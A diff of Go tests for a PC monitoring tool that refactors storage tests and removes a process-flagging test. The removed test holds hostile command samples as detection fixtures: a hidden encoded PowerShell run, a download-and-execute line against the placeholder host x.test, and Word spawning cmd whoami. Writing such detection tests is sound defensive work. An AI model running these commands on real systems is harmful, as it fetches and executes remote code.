@@ -10,6 +10,7 @@ import (
 	"time"
 
 	"lookylook/internal/model"
+	"lookylook/internal/store"
 )
 
 func runSim(t *testing.T, secs int) *Hub {
@@ -84,7 +85,7 @@ func TestStoreRoundTrip(t *testing.T) {
 	}
 	for _, ms := range []int64{300_000, 900_000} { // from packed blocks, then straight from the files
 		n := int64(0)
-		st.each(last.T-ms, last.T, func(*model.Tick) { n++ })
+		st.Each(last.T-ms, last.T, func(*model.Tick) { n++ })
 		if n != ms/1000+1 {
 			t.Errorf("%d seconds read back out of %d", n, ms/1000+1)
 		}
@@ -92,7 +93,7 @@ func TestStoreRoundTrip(t *testing.T) {
 	if r := st.Roll(last.T-1200_000, last.T); len(r) < 19 {
 		t.Errorf("roll %d", len(r))
 	}
-	h.ring = memory{}
+	h.ring = store.Recent{}
 	if at := h.At(last.T - 300_500); at == nil || at.T != last.T-301_000+0 && at.T != last.T-300_000 {
 		t.Errorf("at %+v", at)
 	}
@@ -100,30 +101,6 @@ func TestStoreRoundTrip(t *testing.T) {
 		t.Error("span")
 	}
 	fmt.Printf("disk use per day: %.1f MB compressed-ish\n", float64(st.Size())/1200*86400/1e6)
-}
-
-func TestFlagRules(t *testing.T) {
-	f := NewFlagger()
-	f.Started(ProcStart{Exe: "svchost.exe", Path: `C:\Windows\System32\svchost.exe`, Signed: 1})
-	f.Started(ProcStart{Exe: "explorer.exe", Path: `C:\Windows\explorer.exe`, Signed: 1})
-	f.Started(ProcStart{Exe: "powershell.exe", Path: `C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe`, Cmd: `powershell -NoProfile -Command "Get-Date"`, Signed: 1})
-	f.Started(ProcStart{Exe: "Discord.exe", Path: `C:\Users\g\AppData\Local\Discord\Discord.exe`, Signed: 1})
-	if len(f.flags) != 0 {
-		t.Fatalf("false flags: %d", len(f.flags))
-	}
-	bad := []ProcStart{
-		{Exe: "svchost.exe", Path: `C:\Users\g\AppData\Roaming\svchost.exe`, Signed: 2},
-		{Exe: "powershell.exe", Path: `C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe`, Cmd: `powershell -w hidden -enc ` + strings.Repeat("QWxh", 20), Signed: 1},
-		{Exe: "powershell.exe", Path: `C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe`, Cmd: `powershell "iex (iwr https://x.test/a.ps1)"`, Signed: 1},
-		{Exe: "cmd.exe", Path: `C:\Windows\System32\cmd.exe`, Cmd: `cmd /c whoami`, ParentExe: "WINWORD.EXE", Signed: 1},
-		{Exe: "free.exe", Path: `C:\Users\g\Downloads\free.exe`, Signed: 2},
-	}
-	for i, b := range bad {
-		f.Started(b)
-		if len(f.flags) != i+1 {
-			t.Errorf("%d not flagged once: have %d", i, len(f.flags))
-		}
-	}
 }
 
 // The PC dies mid-game while the graphics driver is misbehaving. On the next
@@ -170,7 +147,7 @@ func TestHardCrash(t *testing.T) {
 func TestFolderStaysSmall(t *testing.T) {
 	h := runSim(t, 1500)
 	st := h.store
-	files, _ := filepath.Glob(filepath.Join(st.dir, "raw", "*", "*"))
+	files, _ := filepath.Glob(filepath.Join(st.Dir, "raw", "*", "*"))
 	if len(files) < 5 {
 		t.Fatal(files)
 	}
@@ -182,22 +159,22 @@ func TestFolderStaysSmall(t *testing.T) {
 	for _, f := range files[:len(files)-1] {
 		os.Chtimes(f, time.Now(), time.Now().Add(-30*time.Hour))
 	}
-	os.WriteFile(filepath.Join(st.dir, "inc", "ffffffffffff.json"), []byte("[]"), 0o644)
-	os.WriteFile(filepath.Join(st.dir, "tune.json.tmp"), []byte("{"), 0o644)
-	os.WriteFile(filepath.Join(st.dir, "inc", "new.json"), []byte("[]"), 0o644)
+	os.WriteFile(filepath.Join(st.Dir, "inc", "ffffffffffff.json"), []byte("[]"), 0o644)
+	os.WriteFile(filepath.Join(st.Dir, "tune.json.tmp"), []byte("{"), 0o644)
+	os.WriteFile(filepath.Join(st.Dir, "inc", "new.json"), []byte("[]"), 0o644)
 	for _, f := range []string{"inc/ffffffffffff.json", "tune.json.tmp"} {
-		os.Chtimes(filepath.Join(st.dir, f), time.Now(), time.Now().Add(-30*time.Hour))
+		os.Chtimes(filepath.Join(st.Dir, f), time.Now(), time.Now().Add(-30*time.Hour))
 	}
 	incs, kept := len(h.incs), 0
 	h.Sweep()
-	left, _ := filepath.Glob(filepath.Join(st.dir, "inc", "*"))
+	left, _ := filepath.Glob(filepath.Join(st.Dir, "inc", "*"))
 	for _, f := range left {
 		kept += model.B2i(filepath.Base(f) == "new.json")
 		if strings.Contains(f, "ffffffffffff") {
 			t.Error("a frame record of nothing stayed")
 		}
 	}
-	if _, err := os.Stat(filepath.Join(st.dir, "tune.json.tmp")); err == nil || kept != 1 || len(h.incs) != incs {
+	if _, err := os.Stat(filepath.Join(st.Dir, "tune.json.tmp")); err == nil || kept != 1 || len(h.incs) != incs {
 		t.Error("swept the wrong things")
 	}
 	want := size * 3 / 4
@@ -209,25 +186,5 @@ func TestFolderStaysSmall(t *testing.T) {
 	}
 	if _, err := os.Stat(files[len(files)-1]); err != nil {
 		t.Error("the newest is gone")
-	}
-}
-
-func TestNothingIsWrittenAfterClosing(t *testing.T) {
-	dir := t.TempDir()
-	st, err := NewStore(dir)
-	if err != nil {
-		t.Fatal(err)
-	}
-	at := blockOf(1_760_000_400_000)
-	for i := int64(0); i < 4; i++ {
-		for s := int64(0); s < 200; s++ {
-			st.Add(&model.Tick{T: at + i*blockMs + s*1000})
-		}
-	}
-	st.Close()
-	open, _ := filepath.Glob(filepath.Join(dir, "raw", "*", "*.tmp"))
-	plain, _ := filepath.Glob(filepath.Join(dir, "raw", "*", "*.jsonl"))
-	if len(open) != 0 || len(plain) != 1 {
-		t.Errorf("%d blocks half packed and %d unpacked, want 0 and only the last", len(open), len(plain))
 	}
 }
